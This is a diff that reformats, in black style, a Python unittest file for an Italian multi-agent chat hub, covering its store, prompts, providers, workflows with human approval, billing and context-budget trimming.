@@ -129,8 +129,7 @@ def _temp_store() -> Store:
 
 def _script(body: str) -> str:
     """Writes a helper script and returns a command line that runs it."""
-    handle = tempfile.NamedTemporaryFile("w", suffix=".py", delete=False,
-                                         encoding="utf-8")
+    handle = tempfile.NamedTemporaryFile("w", suffix=".py", delete=False, encoding="utf-8")
     handle.write(body)
     handle.close()
     return f"{sys.executable} {handle.name}"
@@ -158,23 +157,26 @@ def _wait_for(condition, seconds: float = 10.0) -> bool:
 
 # ------------------------------------------------------------------ store
 
-class TestSecrets(unittest.TestCase):
 
+class TestSecrets(unittest.TestCase):
     def test_roundtrip_survives_unicode(self):
         for secret in ("sk-abc123", "chiave con spazi e accenti: perche'", "x" * 500):
             self.assertEqual(unseal(seal(secret)), secret)
 
     def test_storage_declares_how_it_protected_the_secret(self):
         sealed = seal("sk-test")
-        self.assertTrue(sealed.startswith(("dpapi:", "fernet:", "plain:")),
-                        "the prefix is what makes the protection honest")
+        self.assertTrue(
+            sealed.startswith(("dpapi:", "fernet:", "plain:")),
+            "the prefix is what makes the protection honest",
+        )
         if not sys.platform.startswith("win"):
-            self.assertTrue(sealed.startswith(("fernet:", "plain:")),
-                            "off Windows there is no DPAPI: the secret must say how")
+            self.assertTrue(
+                sealed.startswith(("fernet:", "plain:")),
+                "off Windows there is no DPAPI: the secret must say how",
+            )
 
 
 class TestStore(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
 
@@ -183,26 +185,29 @@ class TestStore(unittest.TestCase):
         self.assertNotIn("secret", credential)
         self.assertNotIn("sk-0123456789abcd", json.dumps(credential))
         self.assertEqual(credential["hint"], "...abcd")
-        self.assertEqual(self.store.credential_secret(credential["id"]),
-                         "sk-0123456789abcd")
+        self.assertEqual(self.store.credential_secret(credential["id"]), "sk-0123456789abcd")
 
     def test_short_secret_gets_no_hint_at_all(self):
         credential = self.store.add_credential("custom", "", "corta")
         self.assertEqual(credential["hint"], "(corta)")
 
     def test_agent_keeps_structured_fields_across_a_roundtrip(self):
-        agent = self.store.add_agent(name="Dora", kind="api", provider="deepseek",
-                                     model="deepseek-chat", role="critica",
-                                     capabilities=["analisi", "sicurezza"],
-                                     params={"temperature": 0.2})
+        agent = self.store.add_agent(
+            name="Dora",
+            kind="api",
+            provider="deepseek",
+            model="deepseek-chat",
+            role="critica",
+            capabilities=["analisi", "sicurezza"],
+            params={"temperature": 0.2},
+        )
         again = self.store.agent(agent["id"])
         self.assertEqual(again["capabilities"], ["analisi", "sicurezza"])
         self.assertEqual(again["params"], {"temperature": 0.2})
         self.assertTrue(again["enabled"])
 
     def test_update_agent_touches_only_the_fields_given(self):
-        agent = self.store.add_agent(name="Bruno", role="propone",
-                                     capabilities=["codice"])
+        agent = self.store.add_agent(name="Bruno", role="propone", capabilities=["codice"])
         updated = self.store.update_agent(agent["id"], role="rivede")
         self.assertEqual(updated["role"], "rivede")
         self.assertEqual(updated["name"], "Bruno")
@@ -213,8 +218,7 @@ class TestStore(unittest.TestCase):
         second = self.store.add_agent(name="B")
         room = self.store.add_room("Sala", "argomento")
         self.store.set_room_members(room["id"], [second["id"], first["id"]])
-        self.assertEqual(self.store.room(room["id"])["members"],
-                         [second["id"], first["id"]])
+        self.assertEqual(self.store.room(room["id"])["members"], [second["id"], first["id"]])
 
     def test_deleting_a_room_takes_its_transcript_with_it(self):
         room = self.store.add_room("Sala")
@@ -227,8 +231,7 @@ class TestStore(unittest.TestCase):
     def test_threads_do_not_leak_into_each_other(self):
         self.store.add_message("agent:one", "user", "Operatore", "privato")
         self.store.add_message("room:two", "user", "Operatore", "pubblico")
-        self.assertEqual([m["text"] for m in self.store.messages("agent:one")],
-                         ["privato"])
+        self.assertEqual([m["text"] for m in self.store.messages("agent:one")], ["privato"])
 
     def test_messages_come_back_oldest_first_even_when_limited(self):
         for index in range(5):
@@ -244,28 +247,50 @@ class TestStore(unittest.TestCase):
     def test_a_database_from_the_old_version_gains_the_missing_column(self):
         handle = Path(tempfile.mkdtemp()) / "vecchio.sqlite3"
         old_db = sqlite3.connect(str(handle))
-        old_db.execute("CREATE TABLE messages (id TEXT PRIMARY KEY, thread TEXT,"
-                       " role TEXT, author TEXT, agent_id TEXT, text TEXT,"
-                       " tokens_in INTEGER, tokens_out INTEGER, cost_usd REAL,"
-                       " ms INTEGER, created_at REAL)")
-        old_db.execute("INSERT INTO messages VALUES ('a','agent:1','user','Io','',"
-                       "'vecchio',0,0,0,0,1.0)")
+        old_db.execute(
+            "CREATE TABLE messages (id TEXT PRIMARY KEY, thread TEXT,"
+            " role TEXT, author TEXT, agent_id TEXT, text TEXT,"
+            " tokens_in INTEGER, tokens_out INTEGER, cost_usd REAL,"
+            " ms INTEGER, created_at REAL)"
+        )
+        old_db.execute(
+            "INSERT INTO messages VALUES ('a','agent:1','user','Io','','vecchio',0,0,0,0,1.0)"
+        )
         old_db.commit()
         old_db.close()
 
         store = Store(handle)
-        self.assertEqual(store.messages("agent:1")[0]["cacheRead"], 0,
-                         "old rows must still read, with a sane default")
+        self.assertEqual(
+            store.messages("agent:1")[0]["cacheRead"],
+            0,
+            "old rows must still read, with a sane default",
+        )
         fresh = store.add_message("agent:1", "agent", "Dora", "nuovo", cache_read=5)
         self.assertEqual(fresh["cacheRead"], 5)
         store.close()
 
     def test_totals_add_up_tokens_and_cost(self):
         agent = self.store.add_agent(name="Conta")
-        self.store.add_message("agent:x", "agent", "Conta", "a", agent_id=agent["id"],
-                               tokens_in=10, tokens_out=5, cost_usd=0.01)
-        self.store.add_message("agent:x", "agent", "Conta", "b", agent_id=agent["id"],
-                               tokens_in=7, tokens_out=3, cost_usd=0.02)
+        self.store.add_message(
+            "agent:x",
+            "agent",
+            "Conta",
+            "a",
+            agent_id=agent["id"],
+            tokens_in=10,
+            tokens_out=5,
+            cost_usd=0.01,
+        )
+        self.store.add_message(
+            "agent:x",
+            "agent",
+            "Conta",
+            "b",
+            agent_id=agent["id"],
+            tokens_in=7,
+            tokens_out=3,
+            cost_usd=0.02,
+        )
         totals = self.store.totals()
         self.assertEqual((totals["tokensIn"], totals["tokensOut"]), (17, 8))
         self.assertAlmostEqual(totals["costUsd"], 0.03, places=4)
@@ -274,18 +299,23 @@ class TestStore(unittest.TestCase):
 
 # ----------------------------------------------------------------- prompt
 
-class TestPrompt(unittest.TestCase):
 
+class TestPrompt(unittest.TestCase):
     def test_identity_states_name_role_capabilities_and_the_limit(self):
-        agent = {"name": "Dora", "role": "critica le proposte",
-                 "capabilities": ["analisi"], "instructions": "Rispondi in italiano."}
+        agent = {
+            "name": "Dora",
+            "role": "critica le proposte",
+            "capabilities": ["analisi"],
+            "instructions": "Rispondi in italiano.",
+        }
         system = compose_identity(agent)
         self.assertIn("Ti chiami Dora", system)
         self.assertIn("critica le proposte", system)
         self.assertIn("analisi", system)
         self.assertIn("Rispondi in italiano.", system)
-        self.assertIn("invece di improvvisare", system,
-                      "an agent must be told to admit what it cannot do")
+        self.assertIn(
+            "invece di improvvisare", system, "an agent must be told to admit what it cannot do"
+        )
 
     def test_identity_stays_silent_about_what_was_not_configured(self):
         system = compose_identity({"name": "Nudo"})
@@ -295,8 +325,10 @@ class TestPrompt(unittest.TestCase):
 
     def test_room_context_names_the_others_and_never_the_speaker(self):
         room = {"name": "Sala progetto", "topic": "il rilascio"}
-        members = [{"id": "1", "name": "Bruno", "role": "propone"},
-                   {"id": "2", "name": "Dora", "role": "critica"}]
+        members = [
+            {"id": "1", "name": "Bruno", "role": "propone"},
+            {"id": "2", "name": "Dora", "role": "critica"},
+        ]
         context = compose_room_context(room, members, members[0])
         self.assertIn("Sala progetto", context)
         self.assertIn("il rilascio", context)
@@ -307,7 +339,6 @@ class TestPrompt(unittest.TestCase):
 
 
 class TestBudget(unittest.TestCase):
-
     def test_fit_to_budget_with_zero_or_negative_budget_keeps_newest_single_line(self):
         pieces = ["prima", "seconda", "terza"]
         kept, trimmed = fit_to_budget(pieces, 0)
@@ -321,13 +352,18 @@ class TestBudget(unittest.TestCase):
 
 # -------------------------------------------------------------- providers
 
-class TestTerminalProvider(unittest.TestCase):
 
+class TestTerminalProvider(unittest.TestCase):
     def test_the_prompt_reaches_the_command_on_stdin(self):
         agent = {"kind": "terminal", "params": {"command": _script(ECHO_SCRIPT)}}
         chunks = []
-        providers.run(agent, "", "sistema", [{"role": "user", "content": "ciao mondo"}],
-                      lambda text, channel="text": chunks.append(text))
+        providers.run(
+            agent,
+            "",
+            "sistema",
+            [{"role": "user", "content": "ciao mondo"}],
+            lambda text, channel="text": chunks.append(text),
+        )
         self.assertIn("ECO:Tu: ciao mondo", "".join(chunks))
 
     def test_a_terminal_agent_without_a_command_says_so(self):
@@ -338,27 +374,37 @@ class TestTerminalProvider(unittest.TestCase):
     def test_a_failing_command_surfaces_its_stderr(self):
         command = _script("import sys; sys.stderr.write('rotto'); sys.exit(2)")
         with self.assertRaises(ProviderError) as caught:
-            providers.run({"kind": "terminal", "params": {"command": command}},
-                          "", "", [{"role": "user", "content": "x"}], lambda *_: None)
+            providers.run(
+                {"kind": "terminal", "params": {"command": command}},
+                "",
+                "",
+                [{"role": "user", "content": "x"}],
+                lambda *_: None,
+            )
         self.assertIn("rotto", str(caught.exception))
 
     def test_stream_json_output_is_unwrapped_into_plain_text(self):
-        agent = {"kind": "terminal",
-                 "params": {"command": _script(STREAM_JSON_SCRIPT), "streamJson": True}}
+        agent = {
+            "kind": "terminal",
+            "params": {"command": _script(STREAM_JSON_SCRIPT), "streamJson": True},
+        }
         chunks = []
-        providers.run(agent, "", "", [{"role": "user", "content": "x"}],
-                      lambda text, channel="text": chunks.append(text))
+        providers.run(
+            agent,
+            "",
+            "",
+            [{"role": "user", "content": "x"}],
+            lambda text, channel="text": chunks.append(text),
+        )
         self.assertIn("ciao", "".join(chunks))
         self.assertNotIn("{", "".join(chunks), "the JSON envelope must not reach the chat")
 
     def test_a_command_that_never_ends_is_stopped_by_its_timeout(self):
         command = _script("import time; time.sleep(30)")
-        agent = {"kind": "terminal",
-                 "params": {"command": command, "timeoutSeconds": 1}}
+        agent = {"kind": "terminal", "params": {"command": command, "timeoutSeconds": 1}}
         started = time.time()
         with self.assertRaises(ProviderError) as caught:
-            providers.run(agent, "", "", [{"role": "user", "content": "x"}],
-                          lambda *_: None)
+            providers.run(agent, "", "", [{"role": "user", "content": "x"}], lambda *_: None)
         self.assertIn("1s", str(caught.exception))
         self.assertLess(time.time() - started, 15, "the timeout must actually fire")
 
@@ -371,19 +417,19 @@ class TestTerminalProvider(unittest.TestCase):
         for _ in range(5):
             providers.run(agent, "", "", message, lambda *_: None)
         after = len(os.listdir("/proc/self/fd"))
-        self.assertLessEqual(after - before, 1,
-                             "every reply used to leak stdin, stdout and stderr")
+        self.assertLessEqual(after - before, 1, "every reply used to leak stdin, stdout and stderr")
 
     def test_flatten_labels_both_sides_of_the_exchange(self):
-        flat = providers._flatten("SISTEMA", [{"role": "user", "content": "domanda"},
-                                              {"role": "assistant", "content": "risposta"}])
+        flat = providers._flatten(
+            "SISTEMA",
+            [{"role": "user", "content": "domanda"}, {"role": "assistant", "content": "risposta"}],
+        )
         self.assertIn("SISTEMA", flat)
         self.assertIn("Tu: domanda", flat)
         self.assertIn("Assistente: risposta", flat)
 
 
 class TestProbe(unittest.TestCase):
-
     def test_an_api_agent_needs_a_key_and_a_model(self):
         agent = {"kind": "api", "provider": "deepseek", "model": "deepseek-chat"}
         self.assertEqual(providers.probe(agent, "sk-x"), (True, ""))
@@ -395,16 +441,17 @@ class TestProbe(unittest.TestCase):
         self.assertIn("modello", why)
 
     def test_ollama_needs_nothing(self):
-        self.assertEqual(providers.probe({"kind": "api", "provider": "ollama"}, ""),
-                         (True, ""))
+        self.assertEqual(providers.probe({"kind": "api", "provider": "ollama"}, ""), (True, ""))
 
     def test_a_terminal_agent_needs_only_its_command(self):
-        self.assertEqual(providers.probe({"kind": "terminal",
-                                          "params": {"command": "echo"}}, ""), (True, ""))
+        self.assertEqual(
+            providers.probe({"kind": "terminal", "params": {"command": "echo"}}, ""), (True, "")
+        )
         self.assertFalse(providers.probe({"kind": "terminal", "params": {}}, "")[0])
 
 
 # -------------------------------------------------------------------- hub
+
 
 class FakeProvider:
     """Stands in for a model: records what it was asked, answers predictably."""
@@ -415,10 +462,17 @@ class FakeProvider:
         self.fail = fail
         self.usage = usage
 
-    def __call__(self, agent, secret, system, messages, on_chunk,
-                 cancelled=lambda: False, register=lambda _p: None):
-        self.calls.append({"agent": agent["name"], "system": system,
-                           "messages": messages})
+    def __call__(
+        self,
+        agent,
+        secret,
+        system,
+        messages,
+        on_chunk,
+        cancelled=lambda: False,
+        register=lambda _p: None,
+    ):
+        self.calls.append({"agent": agent["name"], "system": system, "messages": messages})
         if self.fail:
             raise ProviderError(self.fail)
         on_chunk(self.reply(agent, messages))
@@ -428,14 +482,15 @@ class FakeProvider:
 
 
 class TestKnowledge(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
 
     def test_a_document_is_chunked_and_searchable(self):
         doc = self.store.knowledge.ingest(
-            "Linee guida", "Il server si avvia con python -m agenthub.cli. "
-            "La chiave di DeepSeek sta nel pannello chiavi.")
+            "Linee guida",
+            "Il server si avvia con python -m agenthub.cli. "
+            "La chiave di DeepSeek sta nel pannello chiavi.",
+        )
         self.assertGreaterEqual(doc["chunks"], 1)
         hits = self.store.knowledge.search("chiave deepseek")
         self.assertTrue(hits)
@@ -453,8 +508,9 @@ class TestKnowledge(unittest.TestCase):
         self.assertEqual(self.store.knowledge.context_for("niente in comune"), "")
 
     def test_ingest_url_stores_the_source(self):
-        with mock.patch("agenthub.parsers.fetch_text",
-                        return_value="il server ascolta sulla porta 8801"):
+        with mock.patch(
+            "agenthub.parsers.fetch_text", return_value="il server ascolta sulla porta 8801"
+        ):
             doc = self.store.knowledge.ingest_url("https://esempio.it/guida")
         self.assertEqual(doc["title"], "https://esempio.it/guida")
         self.assertGreaterEqual(doc["chunks"], 1)
@@ -462,8 +518,9 @@ class TestKnowledge(unittest.TestCase):
         self.assertEqual(hits[0]["url"], "https://esempio.it/guida")
 
     def test_citations_carry_the_source_url(self):
-        self.store.knowledge.ingest("Verbale", "la riunione e' alle dieci",
-                                    url="https://esempio.it/verbale")
+        self.store.knowledge.ingest(
+            "Verbale", "la riunione e' alle dieci", url="https://esempio.it/verbale"
+        )
         hits = self.store.knowledge.search("riunione")
         self.assertEqual(hits[0]["source"], "Verbale")
         self.assertEqual(hits[0]["url"], "https://esempio.it/verbale")
@@ -477,7 +534,6 @@ class TestKnowledge(unittest.TestCase):
 
 
 class TestSandbox(unittest.TestCase):
-
     def test_wrap_returns_none_when_docker_is_missing(self):
         with mock.patch("agenthub.sandbox.available", return_value=False):
             self.assertIsNone(sandbox.wrap(["ls"], "/tmp"))
@@ -504,7 +560,6 @@ class _TelegramHub:
 
 
 class TestTelegram(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
         self.bot = channels.Telegram(self.store, _TelegramHub(self.store))
@@ -529,11 +584,10 @@ class TestTelegram(unittest.TestCase):
         self.store.add_agent(name="Dora")
         self.store.set_setting("telegram_agent", "Dora")
         self.bot._handle({"update_id": 1, "message": {"chat": {"id": 1}, "text": ""}})
-        self.bot._handle({"update_id": 2})   # nessun messaggio dentro
+        self.bot._handle({"update_id": 2})  # nessun messaggio dentro
 
 
 class TestAuth(unittest.TestCase):
-
     def test_a_password_round_trips_and_rejects_a_wrong_one(self):
         stored = auth.hash_password("segreta")
         self.assertNotIn("segreta", stored)
@@ -545,12 +599,10 @@ class TestAuth(unittest.TestCase):
         self.assertFalse(auth.verify_password("x", ""))
 
     def test_each_hash_has_its_own_salt(self):
-        self.assertNotEqual(auth.hash_password("stessa"),
-                            auth.hash_password("stessa"))
+        self.assertNotEqual(auth.hash_password("stessa"), auth.hash_password("stessa"))
 
 
 class TestUsers(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
 
@@ -568,8 +620,9 @@ class TestUsers(unittest.TestCase):
         self.store.update_user(user["id"], role="admin")
         self.assertEqual(self.store.user(user["id"])["role"], "admin")
         self.store.update_user(user["id"], password=auth.hash_password("nuova"))
-        self.assertTrue(auth.verify_password(
-            "nuova", self.store.user_by_username("luca")["password"]))
+        self.assertTrue(
+            auth.verify_password("nuova", self.store.user_by_username("luca")["password"])
+        )
 
     def test_delete_user(self):
         user = self.store.add_user("luca", "x", "operator")
@@ -588,7 +641,6 @@ class TestUsers(unittest.TestCase):
 
 
 class TestOwnership(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
         self.admin = self.store.add_user("admin", "x", "admin")
@@ -638,43 +690,57 @@ class TestWorkflows(unittest.TestCase):
         self.store = _temp_store()
 
     def test_validate_accepts_a_simple_chain(self):
-        workflows.validate({"nodes": [
-            {"id": "n1", "type": "agent", "agentId": "a"},
-            {"id": "n2", "type": "end"}],
-            "edges": [{"from": "n1", "to": "n2"}]})
+        workflows.validate(
+            {
+                "nodes": [
+                    {"id": "n1", "type": "agent", "agentId": "a"},
+                    {"id": "n2", "type": "end"},
+                ],
+                "edges": [{"from": "n1", "to": "n2"}],
+            }
+        )
 
     def test_validate_rejects_a_graph_without_a_start(self):
-        graph = {"nodes": [{"id": "n1", "type": "agent", "agentId": "a"},
-                           {"id": "n2", "type": "agent", "agentId": "a"}],
-                 "edges": [{"from": "n1", "to": "n2"},
-                           {"from": "n2", "to": "n1"}]}
+        graph = {
+            "nodes": [
+                {"id": "n1", "type": "agent", "agentId": "a"},
+                {"id": "n2", "type": "agent", "agentId": "a"},
+            ],
+            "edges": [{"from": "n1", "to": "n2"}, {"from": "n2", "to": "n1"}],
+        }
         with self.assertRaises(workflows.InvalidGraph):
             workflows.validate(graph)
 
     def test_validate_rejects_an_edge_to_nowhere(self):
-        graph = {"nodes": [{"id": "n1", "type": "agent", "agentId": "a"}],
-                 "edges": [{"from": "n1", "to": "manca"}]}
+        graph = {
+            "nodes": [{"id": "n1", "type": "agent", "agentId": "a"}],
+            "edges": [{"from": "n1", "to": "manca"}],
+        }
         with self.assertRaises(workflows.InvalidGraph):
             workflows.validate(graph)
 
     def test_an_agent_node_requires_an_agent(self):
         with self.assertRaises(workflows.InvalidGraph):
-            workflows.validate({"nodes": [{"id": "n1", "type": "agent"}],
-                                "edges": []})
+            workflows.validate({"nodes": [{"id": "n1", "type": "agent"}], "edges": []})
 
     def test_a_chain_runs_end_to_end_and_reads_the_replies(self):
         agent = self.store.add_agent(name="Dora")
         hub = _FakeWorkflowHub(self.store)
         hub.agents[agent["id"]] = "tutto ok"
-        graph = {"nodes": [
-            {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "comincia"},
-            {"id": "n2", "type": "condition", "value": "ok"},
-            {"id": "n3", "type": "agent", "agentId": agent["id"], "text": "bene"},
-            {"id": "n4", "type": "end"}],
-            "edges": [{"from": "n1", "to": "n2"},
-                      {"from": "n2", "to": "n3", "label": "sì"},
-                      {"from": "n2", "to": "n4", "label": "no"},
-                      {"from": "n3", "to": "n4"}]}
+        graph = {
+            "nodes": [
+                {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "comincia"},
+                {"id": "n2", "type": "condition", "value": "ok"},
+                {"id": "n3", "type": "agent", "agentId": agent["id"], "text": "bene"},
+                {"id": "n4", "type": "end"},
+            ],
+            "edges": [
+                {"from": "n1", "to": "n2"},
+                {"from": "n2", "to": "n3", "label": "sì"},
+                {"from": "n2", "to": "n4", "label": "no"},
+                {"from": "n3", "to": "n4"},
+            ],
+        }
         run = workflows.Run(self.store, hub, lambda e: None, graph)
         result = run.run()
         self.assertEqual(result["state"], "finito")
@@ -684,34 +750,40 @@ class TestWorkflows(unittest.TestCase):
         agent = self.store.add_agent(name="Dora")
         hub = _FakeWorkflowHub(self.store)
         hub.agents[agent["id"]] = "niente da dire"
-        graph = {"nodes": [
-            {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
-            {"id": "n2", "type": "condition", "value": "ok"},
-            {"id": "n3", "type": "agent", "agentId": agent["id"], "text": "no"},
-            {"id": "n4", "type": "end"}],
-            "edges": [{"from": "n1", "to": "n2"},
-                      {"from": "n2", "to": "n3", "label": "sì"},
-                      {"from": "n2", "to": "n4", "label": "no"}]}
+        graph = {
+            "nodes": [
+                {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
+                {"id": "n2", "type": "condition", "value": "ok"},
+                {"id": "n3", "type": "agent", "agentId": agent["id"], "text": "no"},
+                {"id": "n4", "type": "end"},
+            ],
+            "edges": [
+                {"from": "n1", "to": "n2"},
+                {"from": "n2", "to": "n3", "label": "sì"},
+                {"from": "n2", "to": "n4", "label": "no"},
+            ],
+        }
         run = workflows.Run(self.store, hub, lambda e: None, graph)
         run.run()
-        self.assertEqual(hub.calls, ["vai"])   # il ramo «sì» non si esegue
-
+        self.assertEqual(hub.calls, ["vai"])  # il ramo «sì» non si esegue
 
     def test_an_approval_waits_for_a_person_and_carries_on(self):
         agent = self.store.add_agent(name="Dora")
         hub = _FakeWorkflowHub(self.store)
         hub.agents[agent["id"]] = "pronto"
-        graph = {"nodes": [
-            {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
-            {"id": "n2", "type": "approval", "label": "proseguo?"},
-            {"id": "n3", "type": "end"}],
-            "edges": [{"from": "n1", "to": "n2"}, {"from": "n2", "to": "n3"}]}
+        graph = {
+            "nodes": [
+                {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
+                {"id": "n2", "type": "approval", "label": "proseguo?"},
+                {"id": "n3", "type": "end"},
+            ],
+            "edges": [{"from": "n1", "to": "n2"}, {"from": "n2", "to": "n3"}],
+        }
         events = []
         run = workflows.Run(self.store, hub, events.append, graph)
         outcome = {}
         threading.Thread(target=lambda: outcome.update(run.run()), daemon=True).start()
-        self.assertTrue(_wait_for(
-            lambda: any(e["kind"] == "workflowApproval" for e in events), 5))
+        self.assertTrue(_wait_for(lambda: any(e["kind"] == "workflowApproval" for e in events), 5))
         run.approve(True)
         _wait_for(lambda: outcome.get("state") == "finito", 5)
         self.assertEqual(outcome["state"], "finito")
@@ -720,17 +792,19 @@ class TestWorkflows(unittest.TestCase):
         agent = self.store.add_agent(name="Dora")
         hub = _FakeWorkflowHub(self.store)
         hub.agents[agent["id"]] = "pronto"
-        graph = {"nodes": [
-            {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
-            {"id": "n2", "type": "approval", "label": "ok?"},
-            {"id": "n3", "type": "end"}],
-            "edges": [{"from": "n1", "to": "n2"}, {"from": "n2", "to": "n3"}]}
+        graph = {
+            "nodes": [
+                {"id": "n1", "type": "agent", "agentId": agent["id"], "text": "vai"},
+                {"id": "n2", "type": "approval", "label": "ok?"},
+                {"id": "n3", "type": "end"},
+            ],
+            "edges": [{"from": "n1", "to": "n2"}, {"from": "n2", "to": "n3"}],
+        }
         events = []
         run = workflows.Run(self.store, hub, events.append, graph)
         outcome = {}
         threading.Thread(target=lambda: outcome.update(run.run()), daemon=True).start()
-        self.assertTrue(_wait_for(
-            lambda: any(e["kind"] == "workflowApproval" for e in events), 5))
+        self.assertTrue(_wait_for(lambda: any(e["kind"] == "workflowApproval" for e in events), 5))
         run.approve(False)
         _wait_for(lambda: outcome.get("state") == "negato", 5)
         self.assertEqual(outcome["state"], "negato")
@@ -758,7 +832,6 @@ class TestTTS(unittest.TestCase):
 
 
 class HubCase(unittest.TestCase):
-
     def setUp(self):
         self.store = _temp_store()
         self.events: list[dict] = []
@@ -774,11 +847,9 @@ class HubCase(unittest.TestCase):
 
 
 class TestPrivateChat(HubCase):
-
     def test_an_answer_is_stored_after_the_question(self):
         self.install(FakeProvider())
-        agent = self.store.add_agent(name="Dora", kind="api", provider="deepseek",
-                                     model="m")
+        agent = self.store.add_agent(name="Dora", kind="api", provider="deepseek", model="m")
         self.hub.say_to_agent(agent["id"], "che ne pensi?")
         thread = "agent:" + agent["id"]
         self.assertTrue(_wait_for(lambda: len(self.store.messages(thread)) == 2))
@@ -816,20 +887,19 @@ class TestPrivateChat(HubCase):
         self.install(FakeProvider())
         agent = self.store.add_agent(name="Dora")
         self.hub.say_to_agent(agent["id"], "ciao")
-        self.assertTrue(_wait_for(
-            lambda: any(e["kind"] == "chunk" for e in self.events)))
+        self.assertTrue(_wait_for(lambda: any(e["kind"] == "chunk" for e in self.events)))
         kinds = [e["kind"] for e in self.events]
         self.assertLess(kinds.index("jobStart"), kinds.index("chunk"))
         self.assertTrue(_wait_for(lambda: "jobEnd" in [e["kind"] for e in self.events]))
 
 
 class TestBilling(HubCase):
-
     def test_a_reply_is_priced_the_moment_it_is_stored(self):
         # un servizio che dichiara i token ma non il costo: tocca calcolarlo
         self.install(FakeProvider(usage={"tokensIn": 120_000, "tokensOut": 900}))
-        agent = self.store.add_agent(name="Dora", kind="api",
-                                     provider="anthropic", model="claude-sonnet-5")
+        agent = self.store.add_agent(
+            name="Dora", kind="api", provider="anthropic", model="claude-sonnet-5"
+        )
         thread = "agent:" + agent["id"]
         self.hub.say_to_agent(agent["id"], "ciao")
         self.assertTrue(_wait_for(lambda: len(self.store.messages(thread)) == 2))
@@ -842,18 +912,17 @@ class TestBilling(HubCase):
 
     def test_a_model_with_no_price_is_stored_as_unknown_not_as_free(self):
         self.install(FakeProvider(usage={"tokensIn": 1000, "tokensOut": 10}))
-        agent = self.store.add_agent(name="Esotico", kind="api",
-                                     provider="openai", model="gpt-mai-visto")
+        agent = self.store.add_agent(
+            name="Esotico", kind="api", provider="openai", model="gpt-mai-visto"
+        )
         thread = "agent:" + agent["id"]
         self.hub.say_to_agent(agent["id"], "ciao")
         self.assertTrue(_wait_for(lambda: len(self.store.messages(thread)) == 2))
-        self.assertEqual(self.store.messages(thread)[-1]["costSource"],
-                         "sconosciuto")
+        self.assertEqual(self.store.messages(thread)[-1]["costSource"], "sconosciuto")
         self.assertEqual(self.store.spending()["unpriced"], 1)
 
 
 class TestRoom(HubCase):
-
     def room_of_two(self):
         first = self.store.add_agent(name="Bruno", role="propone")
         second = self.store.add_agent(name="Dora", role="critica")
@@ -872,8 +941,9 @@ class TestRoom(HubCase):
         self.assertEqual(authors, ["Operatore", "Bruno", "Dora", "Bruno", "Dora"])
 
     def test_each_speaker_sees_what_the_previous_one_just_said(self):
-        fake = self.install(FakeProvider(
-            reply=lambda agent, messages: f"intervento di {agent['name']}"))
+        fake = self.install(
+            FakeProvider(reply=lambda agent, messages: f"intervento di {agent['name']}")
+        )
         room, _, _ = self.room_of_two()
         self.hub.room_say(room["id"], "partiamo")
         self.hub.room_turn(room["id"], rounds=1)
@@ -929,8 +999,9 @@ class TestRoom(HubCase):
         self.assertTrue(started.wait(5))
         self.hub.stop_room(room["id"])
         time.sleep(1.2)
-        self.assertLess(len(self.store.messages(thread)), 12,
-                        "the chain must not keep running after a stop")
+        self.assertLess(
+            len(self.store.messages(thread)), 12, "the chain must not keep running after a stop"
+        )
 
     def test_an_empty_room_is_refused(self):
         room = self.store.add_room("Vuota")
@@ -939,28 +1010,31 @@ class TestRoom(HubCase):
 
 # ------------------------------------------------------------ budget
 
-class TestContextBudget(unittest.TestCase):
 
+class TestContextBudget(unittest.TestCase):
     def test_the_estimate_grows_with_the_text_and_never_returns_zero(self):
-        self.assertGreater(estimate_tokens("una frase normale di prova " * 30),
-                           estimate_tokens("una frase"))
+        self.assertGreater(
+            estimate_tokens("una frase normale di prova " * 30), estimate_tokens("una frase")
+        )
         self.assertGreaterEqual(estimate_tokens(""), 1)
 
     def test_the_newest_pieces_are_the_ones_kept(self):
         pieces = ["a" * 2000, "b" * 2000, "c" * 2000]
         kept, trimmed = fit_to_budget(pieces, 250)
         self.assertTrue(trimmed)
-        self.assertEqual(kept, pieces[-len(kept):],
-                         "trimming must drop the oldest, in order")
+        self.assertEqual(kept, pieces[-len(kept) :], "trimming must drop the oldest, in order")
 
     def test_trimming_goes_well_under_the_budget_and_not_to_the_brim(self):
         pieces = ["x" * 2000] * 10
         kept, trimmed = fit_to_budget(pieces, 500)
         self.assertTrue(trimmed)
-        self.assertLessEqual(len(kept), 3,
-                             "cutting to the brim would mean cutting again next"
-                             " turn, and a prompt that changes at the front"
-                             " cannot be read from cache")
+        self.assertLessEqual(
+            len(kept),
+            3,
+            "cutting to the brim would mean cutting again next"
+            " turn, and a prompt that changes at the front"
+            " cannot be read from cache",
+        )
 
     def test_nothing_is_trimmed_when_everything_fits(self):
         kept, trimmed = fit_to_budget(["corto", "anche"], 10_000)
@@ -974,13 +1048,11 @@ class TestContextBudget(unittest.TestCase):
 
     def test_an_agent_can_set_its_own_budget_and_a_broken_value_is_ignored(self):
         self.assertEqual(budget_of({"params": {"contextBudget": 8000}}), 8000)
-        self.assertEqual(budget_of({"params": {"contextBudget": "boh"}}),
-                         hub_module.CONTEXT_BUDGET)
+        self.assertEqual(budget_of({"params": {"contextBudget": "boh"}}), hub_module.CONTEXT_BUDGET)
         self.assertGreaterEqual(budget_of({"params": {"contextBudget": 1}}), 500)
 
 
 class TestBudgetInPractice(HubCase):
-
     def test_an_old_private_history_is_trimmed_but_the_last_question_stays(self):
         fake = self.install(FakeProvider())
         agent = self.store.add_agent(name="Corta", params={"contextBudget": 600})
@@ -999,8 +1071,9 @@ class TestBudgetInPractice(HubCase):
         room = self.store.add_room("Sala lunga")
         self.store.set_room_members(room["id"], [first["id"]])
         for index in range(6):
-            self.store.add_message("room:" + room["id"], "user", "Operatore",
-                                   f"riga {index} " + "y" * 700)
+            self.store.add_message(
+                "room:" + room["id"], "user", "Operatore", f"riga {index} " + "y" * 700
+            )
         self.hub.room_turn(room["id"], rounds=1)
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
